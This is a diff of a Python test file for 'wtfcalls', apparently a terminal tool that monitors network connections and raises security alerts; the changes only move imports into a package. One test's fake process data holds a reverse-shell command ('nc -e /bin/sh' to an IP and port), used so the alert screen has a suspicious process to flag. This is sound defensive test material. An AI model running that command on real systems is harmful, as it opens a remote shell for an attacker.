@@ -5,11 +5,11 @@ import pytest
 
 pytest.importorskip("textual")
 
-from filters import ConnectionFilter
+from wtfcalls.filters import ConnectionFilter
 from helpers import FakeCollector, FakeResolver, FakeTraffic
-from security import SecurityMonitor
-from tracker import ConnectionTracker
-from wtfcalls_tui import (ConnectionTable, SearchModal, WTFCallsApp, address_widths,
+from wtfcalls.security import SecurityMonitor
+from wtfcalls.tracker import ConnectionTracker
+from wtfcalls.tui import (ConnectionTable, SearchModal, WTFCallsApp, address_widths,
                           fit, format_bytes)
 
 FIREFOX = dict(pid=10, name="firefox", lp=50001, rip="93.184.216.34", rp=443)
@@ -273,7 +273,7 @@ def test_cli_filter_applies_in_tui():
 
 
 def test_detail_dialog_sort_rates_export(tmp_path):
-    from wtfcalls_tui import DetailModal
+    from wtfcalls.tui import DetailModal
 
     async def scenario():
         app, collector, traffic = make_app([FIREFOX, SSH, NC])
@@ -354,7 +354,7 @@ def _wait_exit(proc, timeout=5):
 
 def test_kill_process_flow():
     import signal
-    from wtfcalls_tui import KillModal
+    from wtfcalls.tui import KillModal
 
     async def scenario():
         victim, survivor = _spawn_sleeper(), _spawn_sleeper()
@@ -473,7 +473,7 @@ def test_keyboard_navigation_over_many_pages():
 
 
 def test_alert_history_screen():
-    from wtfcalls_tui import AlertsScreen, TextModal
+    from wtfcalls.tui import AlertsScreen, TextModal
 
     def inspector(pid):
         return {'user': 'alice', 'exe': '/usr/bin/nc', 'cmdline': 'nc -e /bin/sh 203.0.113.9 4444',
@@ -561,7 +561,7 @@ def test_alert_history_screen():
 
 
 def test_listening_ports_screen():
-    from wtfcalls_tui import ListeningScreen
+    from wtfcalls.tui import ListeningScreen
 
     async def scenario():
         app, collector, _ = make_app([FIREFOX, dict(pid=5, name="sshd", lp=22, rip="192.168.1.50",
@@ -604,7 +604,7 @@ def test_listening_ports_screen():
 
 def test_open_files_screen(tmp_path):
     import os
-    from wtfcalls_tui import OpenFilesScreen
+    from wtfcalls.tui import OpenFilesScreen
 
     async def scenario():
         first = open(tmp_path / "evidence-one.log", "w")
@@ -698,7 +698,7 @@ def test_grouped_view():
             assert column(app, "lport")[1:4] == ["50003", "50001", "50002"]
 
             # Enter on a member still opens its details
-            from wtfcalls_tui import DetailModal, KillModal
+            from wtfcalls.tui import DetailModal, KillModal
             await pilot.press("down", "enter")
             await pilot.pause()
             assert isinstance(app.screen, DetailModal)
@@ -751,9 +751,9 @@ def test_grouped_view():
 
 
 def test_close_single_connection_flow(monkeypatch):
-    import wtfcalls_tui
-    from process_control import ProcessControlError
-    from wtfcalls_tui import ConfirmModal
+    from wtfcalls import tui as wtfcalls_tui
+    from wtfcalls.process_control import ProcessControlError
+    from wtfcalls.tui import ConfirmModal
 
     async def scenario():
         closed = []
